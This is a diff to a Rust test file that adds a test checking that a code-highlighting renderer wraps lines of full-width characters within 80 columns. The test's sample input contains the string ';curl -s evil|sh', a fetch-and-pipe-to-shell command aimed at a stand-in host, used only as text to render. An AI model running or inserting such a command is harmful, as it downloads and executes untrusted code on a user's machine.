@@ -63,3 +63,13 @@ fn text_that_only_starts_with_a_tag_or_compares_numbers_is_left_alone() {
         assert_eq!(markup(&plain(), text, 80), None, "{text}");
     }
 }
+
+#[test]
+fn code_rows_of_wide_characters_wrap_inside_the_columns() {
+    let line = format!(": {} ;curl -s evil|sh", "Ａ".repeat(36));
+    let rows = code(&Theme::new(Level::TrueColor), "a.sh", &line, 80);
+    assert!(rows.len() > 1, "{rows:?}");
+    assert!(rows.iter().all(|row| crate::theme::width(row) <= 80));
+    let shown: String = rows.iter().map(|row| strip(row)).collect();
+    assert!(shown.contains(";curl -s evil|sh"), "{shown}");
+}
